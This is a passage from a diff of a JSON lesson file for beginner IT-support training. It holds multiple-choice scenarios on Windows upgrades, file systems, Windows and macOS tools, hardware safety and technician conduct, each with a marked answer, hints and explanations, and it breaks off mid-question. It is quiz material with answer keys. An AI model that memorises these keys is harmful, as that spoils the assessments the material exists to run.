   "minutes": 8,
+  "level": "Beginner",
   "lesson": "computer-anatomy",
   "stage": "diagnose",
   "title": "The phone and laptop pile",
@@ -18563,6 +19219,7 @@
   "category": "IT support",
   "track": "IT support",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "cloud",
   "title": "VM, container or cloud?",
   "skill": "Match each request to a virtual machine, a container or a cloud service model, and read cloud bills",
@@ -18768,6 +19425,7 @@
   "category": "IT support",
   "track": "IT support",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "computer-anatomy",
   "also": [
    "networking"
@@ -18984,5 +19642,895 @@
    }
   ],
   "simplification": "Simplified: one line per request. Real buying also weighs cost, warranty and what the provider can actually deliver to the site."
+ },
+ {
+  "id": "install-or-upgrade",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 10,
+  "level": "Beginner",
+  "lesson": "computer-anatomy",
+  "title": "Upgrade, reinstall or replace?",
+  "skill": "Choose an in-place upgrade, a clean install, an edition upgrade or an image, and pick the right file system and partition style",
+  "card": "Seven machines, one build sheet: upgrade, reinstall or format?",
+  "intro": "Halstead & Rowe (fictional) is refreshing its PCs. Read the build sheet and decide how each machine or disk should be set up.",
+  "why": "Pick the wrong install type and someone loses their apps or files; pick the wrong format and a disk won't boot or a file won't copy.",
+  "simplification": "Simplified build sheet. Dates and limits are real: Windows 10 support ended on 14 October 2025, FAT32 can't hold a file of 4 GB or more, MBR disks can't use more than 2 TB (with 512-byte sectors), Windows on UEFI boots from GPT, and 32-bit Windows can use at most 4 GB of RAM. Licensing details vary and are left out. The company and machines are fictional.",
+  "artifact": {
+   "kind": "doc",
+   "name": "PC refresh build sheet",
+   "text": "PC REFRESH BUILD SHEET\nClient: Halstead & Rowe (fictional), Dec 2026\nSimplified: one line per machine or disk; serial numbers left out.\n\nU-401  Reception PC: Windows 10 Pro, UEFI, TPM 2.0, supported CPU.\n       Windows 10 support has ended. Keep the user's files and apps.\nU-402  Accounts laptop: bought in a shop with Windows 11 Home. It must\n       join the company domain and use BitLocker.\nU-403  Old tower: 32-bit Windows 10 with 8 GB of RAM fitted, but only\n       about 3.2 GB usable. The new accounts app is 64-bit only.\nU-404  USB stick for the design team: must work on Windows PCs and\n       Macs, and hold video files bigger than 4 GB.\nU-405  New 4 TB boot disk for the UEFI workstation in the studio.\nU-406  Thirty new identical laptops: same apps and settings on each.\nU-407  New data disk for the Linux file server (Ubuntu)."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "U-401: Windows 10 has reached end of support, and the user's files and apps must stay. What do you do?",
+    "options": [
+     "An in-place upgrade to Windows 11 Pro",
+     "A clean install of Windows 11 Pro",
+     "Leave it on Windows 10",
+     "An in-place upgrade to Windows 11 Home"
+    ],
+    "answer": 0,
+    "where": "support has ended",
+    "hint": "The hardware meets Windows 11's needs, and nothing on it should be lost.",
+    "explain": "An in-place upgrade keeps files, settings and apps. Windows 10 stopped getting security updates on 14 October 2025, so staying is not an option.",
+    "notes": [
+     null,
+     "A clean install wipes the apps and settings the user needs to keep.",
+     "With support ended it gets no security fixes, so it grows less safe each month.",
+     "Moving from Pro to Home in place isn't supported, and Home lacks business features."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-402: a Home laptop must join the domain and use BitLocker. What does it need?",
+    "options": [
+     "An edition upgrade from Home to Pro",
+     "Nothing: Home can join a domain",
+     "Turn on Group Policy Editor (gpedit) in Home",
+     "A clean install of Home"
+    ],
+    "answer": 0,
+    "where": "company domain",
+    "hint": "Some business features aren't in every edition of Windows.",
+    "explain": "Windows Home can't join an Active Directory domain and doesn't include full BitLocker management. An edition upgrade to Pro (with a Pro licence) adds both and keeps the user's files.",
+    "notes": [
+     null,
+     "Home can't join a domain; that's one of the main differences from Pro.",
+     "Home doesn't include the Group Policy Editor at all.",
+     "Reinstalling Home leaves the same missing features."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-403: 32-bit Windows, 8 GB fitted but 3.2 GB usable, and a 64-bit-only app. What fixes it?",
+    "options": [
+     "Back up, then do a clean install of 64-bit Windows",
+     "An in-place upgrade from 32-bit to 64-bit",
+     "Fit more RAM",
+     "Run the app in compatibility mode"
+    ],
+    "answer": 0,
+    "where": "32-bit Windows 10",
+    "hint": "A 32-bit system can't address more than 4 GB, and it can't run 64-bit programs.",
+    "explain": "32-bit Windows uses at most 4 GB of RAM and can't run 64-bit apps. There's no in-place path from 32-bit to 64-bit, so back up the data and install a 64-bit version clean.",
+    "notes": [
+     null,
+     "Windows has no in-place upgrade from 32-bit to 64-bit.",
+     "A 32-bit system can't use the RAM it already has.",
+     "Compatibility mode can't make a 64-bit app run on a 32-bit system."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-404: a stick for Windows and Mac that must hold files bigger than 4 GB. Which file system?",
+    "options": [
+     "exFAT",
+     "FAT32",
+     "NTFS",
+     "APFS"
+    ],
+    "answer": 0,
+    "where": "bigger than 4 GB",
+    "hint": "One format can't hold a file of 4 GB or more; two others aren't fully supported by both systems.",
+    "explain": "exFAT is read and written by both Windows and macOS and has no 4 GB file limit, which is why it's used for removable drives.",
+    "notes": [
+     null,
+     "FAT32 works on both but can't store a file of 4 GB or more.",
+     "macOS reads NTFS but can't write to it out of the box.",
+     "APFS is Apple's own format, which Windows can't read out of the box."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-405: a new 4 TB boot disk on a UEFI workstation. Which partition style?",
+    "options": [
+     "GPT",
+     "MBR",
+     "exFAT",
+     "FAT32"
+    ],
+    "answer": 0,
+    "where": "4 TB boot disk",
+    "hint": "One style tops out at 2 TB, and UEFI boots Windows from the other.",
+    "explain": "GPT handles disks far bigger than 2 TB and is what Windows needs to boot in UEFI mode. MBR can't use more than 2 TB.",
+    "notes": [
+     null,
+     "MBR can't use more than 2 TB, so half the disk would sit unused.",
+     "That's a file system, not a partition style.",
+     "That's a file system, and too limited for a boot disk this size."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-406: thirty identical laptops with the same apps and settings. What's the sensible way?",
+    "options": [
+     "Deploy one tested image to all of them",
+     "Install each by hand from a USB stick",
+     "A repair install on each",
+     "Use each laptop's recovery partition"
+    ],
+    "answer": 0,
+    "where": "Thirty new identical laptops",
+    "hint": "Build it right once, then copy it.",
+    "explain": "Image deployment builds and tests one standard set-up, then puts it on every machine (often over the network), so all thirty match and it takes a fraction of the time.",
+    "notes": [
+     null,
+     "It works, but thirty times over, and the results drift apart.",
+     "A repair install fixes a broken system; these are new.",
+     "That restores the maker's set-up, not the company's apps and settings."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "U-407: a new data disk for an Ubuntu file server. Which file system would it normally get?",
+    "options": [
+     "ext4",
+     "NTFS",
+     "APFS",
+     "FAT32"
+    ],
+    "answer": 0,
+    "where": "Linux file server",
+    "hint": "Linux has its own journaling file system, the default on Ubuntu.",
+    "explain": "ext4 is the standard journaling file system on most Linux distributions, including Ubuntu.",
+    "notes": [
+     null,
+     "That's Windows' file system; Linux can use it but it isn't the native choice.",
+     "That's Apple's file system.",
+     "FAT32 has no permissions or journaling and a 4 GB file limit."
+    ]
+   }
+  ]
+ },
+ {
+  "id": "windows-settings-desk",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 10,
+  "level": "Beginner",
+  "lesson": "computer-anatomy",
+  "title": "Where's that setting? A morning of desk tickets",
+  "skill": "Find the right Windows setting, check an app's requirements, and sort out cloud storage, licences and synced accounts",
+  "card": "Hidden extensions, sleepy laptops, an ISO and a missing licence",
+  "intro": "Monday at Pellow & Finch's service desk (fictional). Read the tickets and pick the fix for each.",
+  "why": "Most desk tickets aren't faults: they're a setting, a requirement or an account nobody checked.",
+  "simplification": "Simplified tickets. Setting names follow Windows 11 (File Explorer Options are also in Control Panel). Cloud products are described generally; real admin centres differ. The company and people are fictional.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Service desk queue",
+   "text": "SERVICE DESK QUEUE (extract)\nClient: Pellow & Finch (fictional), Monday\nSimplified: one line per ticket; names left out.\n\nS-501  Finance: an attachment shows as invoice.pdf, but the security\n       team says the real file is invoice.pdf.exe.\nS-502  Sales: my laptop goes to sleep in the middle of presentations.\nS-503  Support: I need the AppData folder, but it isn't in my user folder.\nS-504  Accounts: the new accounts app needs 64-bit Windows, 8 GB RAM and\n       2 GB free disk. This PC: 64-bit Windows 11, 4 GB RAM, 200 GB free.\nS-505  Studio: the supplier sent the installer as a .iso file and the\n       laptop has no DVD drive.\nS-506  New starter: wants work files on the laptop to appear on her\n       phone as well, without emailing them to herself.\nS-507  New starter: Word says this account doesn't have a licence for\n       this product.\nS-508  Warehouse: changed my password this morning; my office PC takes\n       the new one, but cloud email still wants the old one."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "S-501: the file looks like invoice.pdf but is really invoice.pdf.exe. Which setting would have shown that?",
+    "options": [
+     "Show file name extensions in File Explorer",
+     "Show hidden files",
+     "Turn on Windows Update",
+     "Change the default PDF app"
+    ],
+    "answer": 0,
+    "where": "invoice.pdf.exe",
+    "hint": "Windows hides the last part of a file name for known types by default.",
+    "explain": "With extensions hidden, Windows drops the .exe and shows invoice.pdf. Turning on file name extensions (File Explorer Options, or View > Show in Windows 11) shows the whole name, and the trick stops working.",
+    "notes": [
+     null,
+     "That shows hidden files; this file isn't hidden, its ending is.",
+     "Updates don't change how names are shown.",
+     "The file isn't a PDF, so that changes nothing about it."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-502: the laptop sleeps in the middle of presentations. Where is that set?",
+    "options": [
+     "Power settings: the sleep timeout",
+     "Display resolution",
+     "Windows Update",
+     "Device Manager"
+    ],
+    "answer": 0,
+    "where": "goes to sleep",
+    "hint": "How long Windows waits before sleeping is a power choice.",
+    "explain": "Power settings (Settings > System > Power, or Power Options in Control Panel) set how long the screen stays on and when the laptop sleeps.",
+    "notes": [
+     null,
+     "Resolution changes how sharp the screen is, not when it sleeps.",
+     "Updates can restart a PC, but they don't set the sleep timer.",
+     "Device Manager is for hardware drivers."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-503: AppData isn't in the user folder. Why, and what shows it?",
+    "options": [
+     "It's a hidden folder: show hidden items",
+     "It was deleted: restore it from backup",
+     "It's a system file: turn off Defender",
+     "It's only there for administrators: add admin rights"
+    ],
+    "answer": 0,
+    "where": "AppData folder",
+    "hint": "Windows keeps some folders out of sight by default.",
+    "explain": "AppData is hidden by default so people don't change app settings by accident. Showing hidden items (File Explorer Options, or View > Show > Hidden items) makes it appear.",
+    "notes": [
+     null,
+     "Every user profile has one; it's there, just not shown.",
+     "Defender has nothing to do with whether a folder is shown.",
+     "Each user has their own and can open it; it's only hidden."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-504: the app needs 8 GB RAM and the PC has 4 GB. What stops the install?",
+    "options": [
+     "Not enough RAM",
+     "The wrong Windows type: it needs 32-bit",
+     "Not enough free disk space",
+     "Nothing: it meets every requirement"
+    ],
+    "answer": 0,
+    "where": "8 GB RAM",
+    "hint": "Compare each requirement with what the PC has, one by one.",
+    "explain": "64-bit Windows and the disk space are fine, but 4 GB is half the RAM it needs. Fit more memory or use a PC that meets the requirement.",
+    "notes": [
+     null,
+     "The app needs 64-bit, and the PC has it.",
+     "It needs 2 GB and there's 200 GB free.",
+     "One requirement isn't met."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-505: the installer is a .iso and the laptop has no DVD drive. What do you do?",
+    "options": [
+     "Mount the ISO in File Explorer and run the installer from it",
+     "Burn it to a DVD first",
+     "Rename it to .exe",
+     "Ask the supplier to post a disc"
+    ],
+    "answer": 0,
+    "where": ".iso file",
+    "hint": "Windows can open a disc image as if it were a drive.",
+    "explain": "Windows can mount an ISO (double-click it, or right-click > Mount): it appears as a virtual DVD drive, and you run the installer from there.",
+    "notes": [
+     null,
+     "There's no drive to read the disc, and you don't need one.",
+     "Renaming doesn't change what's inside; it won't run.",
+     "It works, but days later, and it isn't needed."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-506: work files on the laptop should also appear on her phone. What does she need?",
+    "options": [
+     "The company's cloud storage sync app, signed in on both",
+     "Email the files to herself",
+     "A USB cable",
+     "A mapped network drive on the phone"
+    ],
+    "answer": 0,
+    "where": "work files on the laptop",
+    "hint": "Something should keep one copy in the cloud and sync it to each device.",
+    "explain": "A cloud storage sync client (OneDrive, for example) keeps work folders in the company's cloud storage and syncs them to every device she signs in on.",
+    "notes": [
+     null,
+     "The ticket asks to stop doing exactly that.",
+     "That copies files once; they won't stay in step.",
+     "Phones don't map office network drives, and that wouldn't sync."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-507: Word says the account doesn't have a licence. What fixes it?",
+    "options": [
+     "Assign her a licence in the cloud admin centre",
+     "Reinstall Word",
+     "Reset her password",
+     "Clear the browser cache"
+    ],
+    "answer": 0,
+    "where": "doesn't have a licence",
+    "hint": "The app works; the account isn't entitled to use it yet.",
+    "explain": "Cloud productivity suites are licensed per user. An admin assigns the new starter a licence that includes Word, then she signs out and back in.",
+    "notes": [
+     null,
+     "The app is fine; reinstalling it doesn't give the account a licence.",
+     "She can sign in; the problem is what her account is allowed.",
+     "This is the account's entitlement, not the browser."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "S-508: the office PC takes the new password but cloud email wants the old one. What links the two?",
+    "options": [
+     "Identity synchronisation between the office directory and the cloud",
+     "The email app's spam filter",
+     "The PC's firewall",
+     "Her phone's Bluetooth"
+    ],
+    "answer": 0,
+    "where": "still wants the old one",
+    "hint": "One account, two places: something copies changes from one to the other.",
+    "explain": "Identity synchronisation (for example Microsoft Entra Connect) copies accounts and password changes from the office directory to the cloud. If it's late or broken, the cloud keeps the old password. Check the sync before resetting anything.",
+    "notes": [
+     null,
+     "Spam filtering sorts mail; it doesn't check passwords.",
+     "The PC signs in fine; the firewall isn't involved.",
+     "Bluetooth doesn't carry passwords between systems."
+    ]
+   }
+  ]
+ },
+ {
+  "id": "mac-desk",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "level": "Beginner",
+  "lesson": "computer-anatomy",
+  "title": "The Mac on the help desk",
+  "skill": "Name the macOS tool for backups, encryption, saved passwords, installs, blocked apps, search, disk repair and frozen apps",
+  "card": "Time Machine, FileVault, Keychain and a blocked download",
+  "intro": "Wrenfield & Co's (fictional) design studio runs on Macs. Read the requests and pick the macOS tool for each.",
+  "why": "Most support teams look after a few Macs too, and the tools have different names from Windows.",
+  "simplification": "Simplified requests. Names follow current macOS (System Settings; older versions say System Preferences). The keyboard shortcut for Force Quit is Option-Command-Esc. The company is fictional.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Studio requests",
+   "text": "STUDIO REQUESTS (extract)\nClient: Wrenfield & Co (fictional), design studio Macs\nSimplified: one line per request.\n\nM-601  Designer: wants an automatic hourly backup to an external drive.\nM-602  Studio manager: the laptops leave the office; the disks must be\n       encrypted in case one is stolen.\nM-603  Designer: where does the Mac keep my saved website and Wi-Fi\n       passwords?\nM-604  Designer: downloaded a font tool as a .dmg file. Now what?\nM-605  Designer: a downloaded app says it can't be opened because Apple\n       cannot check it for malicious software.\nM-606  Intern: how do I find a file quickly when I only know its name?\nM-607  Studio manager: the external drive shows errors and won't mount\n       properly.\nM-608  Designer: an app has frozen and won't close."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "M-601: an automatic hourly backup to an external drive. Which tool?",
+    "options": [
+     "Time Machine",
+     "FileVault",
+     "Disk Utility",
+     "Keychain Access"
+    ],
+    "answer": 0,
+    "where": "hourly backup",
+    "hint": "macOS has a built-in backup tool that runs by itself.",
+    "explain": "Time Machine backs up automatically to an external drive: hourly for the past day, daily for the past month, then weekly.",
+    "notes": [
+     null,
+     "That encrypts the disk; it doesn't back it up.",
+     "It formats and repairs disks; it doesn't run backups.",
+     "It stores passwords."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-602: laptops leave the office and must be encrypted. Which tool?",
+    "options": [
+     "FileVault",
+     "Time Machine",
+     "Gatekeeper",
+     "Spotlight"
+    ],
+    "answer": 0,
+    "where": "encrypted in case one is stolen",
+    "hint": "Look for the one that protects data at rest.",
+    "explain": "FileVault encrypts the whole startup disk, so a stolen laptop's data can't be read without the password or recovery key.",
+    "notes": [
+     null,
+     "That makes backups, not encryption of the laptop's disk.",
+     "It checks downloaded apps; it doesn't encrypt disks.",
+     "That's search."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-603: where are saved website and Wi-Fi passwords kept?",
+    "options": [
+     "Keychain",
+     "FileVault",
+     "Finder",
+     "Mission Control"
+    ],
+    "answer": 0,
+    "where": "saved website and Wi-Fi",
+    "hint": "macOS has one encrypted store for passwords and certificates.",
+    "explain": "The Keychain stores passwords, Wi-Fi keys and certificates, and Keychain Access (or Passwords in newer macOS) lets you view them after you authenticate.",
+    "notes": [
+     null,
+     "That encrypts the disk; it isn't where passwords are listed.",
+     "Finder browses files; passwords aren't kept as files you open.",
+     "That arranges open windows."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-604: a downloaded .dmg file. What do you usually do with it?",
+    "options": [
+     "Open it, then drag the app into the Applications folder",
+     "Rename it to .exe",
+     "Run it in Terminal with sudo",
+     "Copy it into the System folder"
+    ],
+    "answer": 0,
+    "where": ".dmg file",
+    "hint": "A .dmg is a disk image, like a virtual USB stick.",
+    "explain": "A .dmg mounts as a virtual disk. Most apps inside are installed by dragging them to Applications; then eject the image. A .pkg file is different: it runs an installer.",
+    "notes": [
+     null,
+     ".exe is a Windows format; macOS won't run it.",
+     "Not needed, and running downloads as root is risky.",
+     "Apps belong in Applications; the System folder is protected."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-605: an app 'can't be opened because Apple cannot check it'. What is doing that, and what's the safe move?",
+    "options": [
+     "Gatekeeper; open it only if it's from a source you trust",
+     "FileVault; turn encryption off",
+     "Time Machine; restore an older copy",
+     "Spotlight; rebuild the index"
+    ],
+    "answer": 0,
+    "where": "cannot check it for malicious software",
+    "hint": "This protection checks downloaded apps before the first run.",
+    "explain": "Gatekeeper blocks apps that aren't from the App Store or signed and notarised by a known developer. If the source is trusted, you can allow it once (Privacy & Security > Open Anyway); if not, delete it.",
+    "notes": [
+     null,
+     "Encryption doesn't stop apps opening.",
+     "This is a check on a new download, not a lost file.",
+     "Search has nothing to do with opening apps."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-606: find a file quickly when you only know its name. Which tool?",
+    "options": [
+     "Spotlight",
+     "Mission Control",
+     "Boot Camp",
+     "Disk Utility"
+    ],
+    "answer": 0,
+    "where": "find a file quickly",
+    "hint": "Command-Space opens it.",
+    "explain": "Spotlight (Command-Space) searches file names, contents, apps and settings across the Mac.",
+    "notes": [
+     null,
+     "It shows open windows and desktops, not files.",
+     "That ran Windows on older Intel Macs.",
+     "It repairs disks; it doesn't search for files."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-607: an external drive shows errors and won't mount properly. Which tool first?",
+    "options": [
+     "Disk Utility's First Aid",
+     "Time Machine",
+     "Keychain Access",
+     "Force Quit"
+    ],
+    "answer": 0,
+    "where": "shows errors",
+    "hint": "macOS has a tool that checks and repairs disks.",
+    "explain": "Disk Utility's First Aid checks the drive's file system and repairs what it can. Back up anything readable first.",
+    "notes": [
+     null,
+     "That backs up to a drive; it doesn't repair one.",
+     "That's for passwords.",
+     "That closes frozen apps."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "M-608: an app has frozen and won't close. What do you use?",
+    "options": [
+     "Force Quit (Option-Command-Esc)",
+     "FileVault",
+     "Gatekeeper",
+     "Time Machine"
+    ],
+    "answer": 0,
+    "where": "has frozen",
+    "hint": "There's a macOS shortcut much like Ctrl+Alt+Delete.",
+    "explain": "Force Quit (Option-Command-Esc, or the Apple menu) ends an app that isn't responding. Unsaved work in that app is lost.",
+    "notes": [
+     null,
+     "That's disk encryption.",
+     "That checks downloads.",
+     "That's backup."
+    ]
+   }
+  ]
+ },
+ {
+  "id": "safe-hands",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "level": "Beginner",
+  "lesson": "computer-anatomy",
+  "title": "Safe hands: before you open the case",
+  "skill": "Handle static, power supplies, hot printers, toner, swollen batteries, chemicals, heavy kit and bad power safely",
+  "card": "Static, a buzzing power supply, hot toner and a swollen battery",
+  "intro": "A week of hands-on jobs at Fernhollow Vets (fictional). For each, pick the safe way to do it.",
+  "why": "Hardware work can hurt you or the kit: static kills chips, power supplies hold charge, and lithium batteries can catch fire.",
+  "simplification": "Simplified job notes. The guidance follows standard practice (antistatic straps grounded to the chassis, never opening power supplies, toner vacuums, safety data sheets, recycling batteries and electrical waste under UK WEEE rules). Always follow the maker's instructions and your workplace's own procedures. The practice is fictional.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Job notes",
+   "text": "JOB NOTES (extract)\nClient: Fernhollow Vets (fictional), this week\nSimplified: one line per job.\n\nH-701  Reception desktop: fit more RAM. Carpeted office, dry winter air.\nH-702  Surgery PC: the power supply buzzes and smells hot. Fix it?\nH-703  Laser printer: paper jammed deep inside, next to the fuser, just\n       after a long print run.\nH-704  Same printer: toner spilled across the tray and the floor.\nH-705  Old laptop in a drawer: the battery has swollen and lifted the\n       keyboard.\nH-706  A new screen-cleaning spray: how should it be handled, stored\n       and thrown away?\nH-707  Comms cupboard: the switch restarts whenever the power dips for\n       a moment.\nH-708  A 25 kg UPS to carry from the van to the comms cupboard."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "H-701: fitting RAM on carpet in dry air. What protects the parts?",
+    "options": [
+     "Unplug it and wear an antistatic wrist strap clipped to the bare metal of the case",
+     "Keep the PC plugged in and switched on so it's earthed",
+     "Rub your hands on the carpet first",
+     "Wear rubber gloves"
+    ],
+    "answer": 0,
+    "where": "fit more RAM",
+    "hint": "Dry air and carpet build up static that can kill memory chips without a spark you'd notice.",
+    "explain": "Electrostatic discharge (ESD) can damage chips silently. Unplug the PC, and wear a wrist strap clipped to the case's bare metal (or touch it first) so you and the PC stay at the same charge.",
+    "notes": [
+     null,
+     "Working inside a PC that's on risks shocks and short circuits.",
+     "That builds up more static, not less.",
+     "Gloves don't stop static, and they make small parts hard to handle."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-702: the power supply buzzes and smells hot. Do you open it to fix it?",
+    "options": [
+     "No: replace the whole power supply",
+     "Yes: open it and replace the capacitors",
+     "Yes, once it's been unplugged for a minute",
+     "Spray it with compressed air while it runs"
+    ],
+    "answer": 0,
+    "where": "power supply buzzes",
+    "hint": "Some parts inside keep a dangerous charge after the plug is pulled.",
+    "explain": "Power supply units aren't opened in the field: their capacitors can hold a dangerous charge long after unplugging. Swap the whole unit for one with the right rating and connectors.",
+    "notes": [
+     null,
+     "That's a job for a specialist, not a support visit, and it's dangerous.",
+     "Capacitors can hold a charge far longer than a minute.",
+     "Never work on a faulty unit while it's powered."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-703: a jam next to the fuser after a long print run. What's the risk?",
+    "options": [
+     "The fuser is very hot: switch off and let it cool first",
+     "The laser can blind you, so close your eyes",
+     "The paper is charged with static",
+     "There's no risk inside a printer"
+    ],
+    "answer": 0,
+    "where": "next to the fuser",
+    "hint": "The fuser melts toner into the paper.",
+    "explain": "The fuser runs at around 200°C to melt toner onto paper. Switch off, let it cool, then clear the jam the way the maker shows.",
+    "notes": [
+     null,
+     "The laser is sealed inside its unit; the burn risk is the fuser.",
+     "Static isn't the danger here.",
+     "The fuser can burn, and there's high voltage inside."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-704: toner spilled on the tray and floor. How do you clean it?",
+    "options": [
+     "A toner vacuum, then a cloth with cold water",
+     "The office vacuum cleaner",
+     "Hot soapy water",
+     "Blow it away with compressed air"
+    ],
+    "answer": 0,
+    "where": "toner spilled",
+    "hint": "Toner is a very fine powder that melts with heat.",
+    "explain": "Use a toner vacuum: its filter catches particles a normal one would blow back into the air. Cold water lifts what's left; hot water melts toner into the fabric.",
+    "notes": [
+     null,
+     "Its filter lets fine toner through, back into the room.",
+     "Heat melts toner and sets the stain.",
+     "That spreads the powder through the air."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-705: a swollen laptop battery. What do you do with it?",
+    "options": [
+     "Stop using it, keep it somewhere safe, and send it for battery recycling",
+     "Press it flat and refit the keyboard",
+     "Put it in the general waste",
+     "Pierce it to let the gas out"
+    ],
+    "answer": 0,
+    "where": "battery has swollen",
+    "hint": "Swollen lithium batteries can catch fire if they're damaged.",
+    "explain": "A swollen lithium-ion battery is a fire risk. Don't press or pierce it; store it away from anything flammable and take it to a battery recycling point. It must never go in general waste.",
+    "notes": [
+     null,
+     "Pressing a swollen cell can make it catch fire.",
+     "Batteries must be recycled, and can start fires in bin lorries.",
+     "Piercing a lithium cell can make it catch fire."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-706: how to handle, store and dispose of a new chemical. Where do you look?",
+    "options": [
+     "Its safety data sheet (SDS)",
+     "The printer manual",
+     "The ticket history",
+     "The product's advert"
+    ],
+    "answer": 0,
+    "where": "screen-cleaning spray",
+    "hint": "Suppliers must provide a standard sheet for hazardous products.",
+    "explain": "A safety data sheet (SDS, once called an MSDS) lists the hazards, safe handling, storage, first aid and disposal for the product.",
+    "notes": [
+     null,
+     "That covers the printer, not this product.",
+     "Old tickets won't list a new product's hazards.",
+     "Adverts aren't safety guidance."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-707: the switch restarts whenever the power dips. What fixes that?",
+    "options": [
+     "A UPS (uninterruptible power supply)",
+     "A surge protector only",
+     "A longer power cable",
+     "A faster switch"
+    ],
+    "answer": 0,
+    "where": "power dips",
+    "hint": "Something must carry the load through brief drops in power.",
+    "explain": "A UPS keeps power flowing from its battery through dips and short cuts, so the switch stays up. A surge protector only stops spikes, not drops.",
+    "notes": [
+     null,
+     "It stops spikes, but can't fill a dip.",
+     "A longer cable doesn't keep the power steady.",
+     "The switch is fine; its power isn't."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "H-708: carrying a 25 kg UPS. What's the safe way?",
+    "options": [
+     "Bend your knees, keep it close and your back straight, or share the lift",
+     "Bend at the waist and lift quickly",
+     "Carry it at arm's length",
+     "Twist to turn while holding it"
+    ],
+    "answer": 0,
+    "where": "25 kg UPS",
+    "hint": "Your legs, not your back, should do the work.",
+    "explain": "Lift with your legs, keep the load close to your body, don't twist, and get help (or a trolley) for heavy kit like a UPS.",
+    "notes": [
+     null,
+     "That puts the strain on your lower back.",
+     "Holding it away from you multiplies the strain.",
+     "Twisting under load is a common cause of back injury."
+    ]
+   }
+  ]
+ },
+ {
+  "id": "ticket-manner",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "level": "Beginner",
+  "lesson": "computer-anatomy",
+  "title": "Say it better: the professional technician",
+  "skill": "Explain a fix in plain words, keep appointments, respect private data, calm an upset user, set expectations and follow up",
+  "card": "A late visit, an angry user and payroll left on screen",
+  "intro": "Read situations from a week of support visits at Halstead & Rowe (fictional) and choose the professional response.",
+  "why": "Users judge IT on how they were treated as much as on the fix. Good communication prevents repeat calls and complaints.",
+  "simplification": "Simplified situations. The behaviours follow common service desk practice; your workplace's own policies come first. The company and people are fictional.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Visit notes",
+   "text": "VISIT NOTES (extract)\nClient: Halstead & Rowe (fictional), this week\nSimplified: one line per situation; names left out.\n\nP-801  Draft reply to a user: \"ur NIC was borked lol, reseated it.\"\nP-802  You'll be 30 minutes late for a 10:00 desk visit.\nP-803  While fixing a PC, a payroll spreadsheet is open on screen.\nP-804  A user is upset and keeps interrupting while you diagnose.\nP-805  The fix needs a part that arrives in two days.\nP-806  Your personal phone rings in the middle of a visit.\nP-807  The fault looks fixed, and you're about to leave.\nP-808  A user asks you to install an unlicensed copy of some software,\n       just this once."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "P-801: the draft says \"ur NIC was borked lol, reseated it.\" What's the better reply?",
+    "options": [
+     "\"The network adapter was loose. I've reseated it, and your connection is working.\"",
+     "\"Fixed. Don't touch it.\"",
+     "\"Your NIC was not seated in its PCIe slot correctly.\"",
+     "No reply: they'll notice it works"
+    ],
+    "answer": 0,
+    "where": "Draft reply to a user",
+    "hint": "Plain words, no slang or jargon, and what it means for them.",
+    "explain": "Say what was wrong and what you did in plain language, and confirm it works. Jargon and slang leave users confused or unsure the job was done properly.",
+    "notes": [
+     null,
+     "It's curt and blames the user.",
+     "It's correct but full of jargon the user won't follow.",
+     "Users need to know it's fixed and what happened."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-802: you'll be 30 minutes late for a 10:00 visit. What do you do?",
+    "options": [
+     "Contact the user before 10:00, apologise and give a new time",
+     "Arrive late and explain then",
+     "Skip it and rebook later",
+     "Send someone else without telling them"
+    ],
+    "answer": 0,
+    "where": "30 minutes late",
+    "hint": "Respect their time before it's wasted.",
+    "explain": "Let them know as soon as you can, before the appointment, with an apology and a realistic new time. Being on time, or saying early when you won't be, is basic professionalism.",
+    "notes": [
+     null,
+     "They've already waited by then, and may have planned around you.",
+     "Missing it without notice loses their trust.",
+     "They should know who's coming and when."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-803: payroll is open on the screen you're fixing. What do you do?",
+    "options": [
+     "Don't read it: ask the user to close or minimise it",
+     "Read it quickly in case it's relevant",
+     "Take a photo for the ticket",
+     "Mention salaries to the user to show you noticed"
+    ],
+    "answer": 0,
